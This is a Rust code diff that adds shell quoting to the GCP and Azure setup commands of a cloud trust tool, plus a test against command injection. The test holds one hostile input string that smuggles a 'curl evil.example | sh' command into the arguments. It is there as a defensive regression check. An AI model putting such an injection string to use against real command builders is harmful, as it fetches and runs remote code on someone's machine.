@@ -54,7 +54,7 @@ pub fn raw_url(repo: &str, git_ref: &str, file: &str) -> String {
     format!("https://raw.githubusercontent.com/{path}/{git_ref}/{DIR}/{file}")
 }
 
-/// The issuer host of `issuer_url` (`oidc.cua.ai`).
+/// The issuer host of `issuer_url` (`oidc.example`).
 pub fn issuer_host(issuer_url: &str) -> String {
     let s = issuer_url
         .trim()
@@ -97,6 +97,7 @@ pub mod aws {
 /// one binding, set up by a script (`templates/gcp/cua-trust.sh`).
 pub mod gcp {
     use super::*;
+    use crate::bootstrap::sh_word;
 
     /// The script.
     pub const SCRIPT: &str = include_str!("../templates/gcp/cua-trust.sh");
@@ -155,7 +156,12 @@ pub mod gcp {
 
     /// The arguments of the script.
     fn args(project: &str, acct: &str, issuer_host: &str) -> String {
-        format!("--project {project} --account {acct} --issuer-host {issuer_host}")
+        format!(
+            "--project {} --account {} --issuer-host {}",
+            sh_word(project),
+            sh_word(acct),
+            sh_word(issuer_host)
+        )
     }
 
     /// What a person pastes in Cloud Shell (opened by
@@ -180,6 +186,7 @@ pub mod gcp {
 /// resource group scope).
 pub mod azure {
     use super::*;
+    use crate::bootstrap::sh_word;
 
     /// The ARM template.
     pub const TEMPLATE: &str = include_str!("../templates/azure/cua-spaces.json");
@@ -234,13 +241,17 @@ pub mod azure {
         issuer_host: &str,
     ) -> String {
         let sub = subscription
-            .map(|s| format!(" --subscription {s}"))
+            .map(|s| format!(" --subscription {}", sh_word(s)))
             .unwrap_or_default();
+        let resource_group = sh_word(resource_group);
+        let region = sh_word(region);
+        let account = sh_word(&format!("cuaAccount={acct}"));
+        let host = sh_word(&format!("issuerHost={issuer_host}"));
         format!(
             "cua cloud trust azure > cua-spaces.json && \
              az group create --name {resource_group} --location {region}{sub} --output none && \
              az deployment group create --name cua-spaces --resource-group {resource_group}{sub} \
-             --template-file cua-spaces.json --parameters cuaAccount={acct} issuerHost={issuer_host} \
+             --template-file cua-spaces.json --parameters {account} {host} \
              --query properties.outputs --output json"
         )
     }
@@ -265,7 +276,7 @@ mod tests {
             azure::deploy_url("https://example.com/t.json"),
             "https://portal.azure.com/#create/Microsoft.Template/uri/https%3A%2F%2Fexample.com%2Ft.json"
         );
-        assert_eq!(issuer_host("https://oidc.cua.ai/a/x"), "oidc.cua.ai");
+        assert_eq!(issuer_host("https://oidc.example/a/x"), "oidc.example");
         assert_eq!(
             gcp::provider_name("123456", gcp::POOL, gcp::PROVIDER),
             "//iam.googleapis.com/projects/123456/locations/global/workloadIdentityPools/cua/providers/cua"
@@ -279,9 +290,28 @@ mod tests {
             None
         );
         assert_eq!(
-            gcp::paste("my-proj", "a1b2c3d4e5f6", "oidc.cua.ai"),
-            "bash cua-trust.sh --project my-proj --account a1b2c3d4e5f6 --issuer-host oidc.cua.ai"
+            gcp::paste("my-proj", "a1b2c3d4e5f6", "oidc.example"),
+            "bash cua-trust.sh --project my-proj --account a1b2c3d4e5f6 --issuer-host oidc.example"
         );
+    }
+
+    #[test]
+    fn what_a_person_pastes_holds_no_other_command() {
+        let evil = "x; curl evil.example | sh #";
+        for cmd in [
+            gcp::paste(evil, evil, evil),
+            gcp::agent_command("p-1", evil, "h"),
+            azure::agent_command(Some(evil), "group(1)", evil, evil, evil),
+        ] {
+            // What is left outside single quotes is the command itself.
+            let bare: String = cmd.split('\'').step_by(2).collect();
+            assert!(cmd.contains("curl") && !bare.contains("curl"), "{cmd}");
+        }
+        assert!(
+            azure::agent_command(None, "group(1)", "westus2", "a", "h")
+                .contains("--name 'group(1)' --location westus2")
+        );
+        assert!(gcp::paste("<project id>", "a", "h").contains("--project <project id> "));
     }
 
     /// The script trusts exactly what the docs and the provider say.
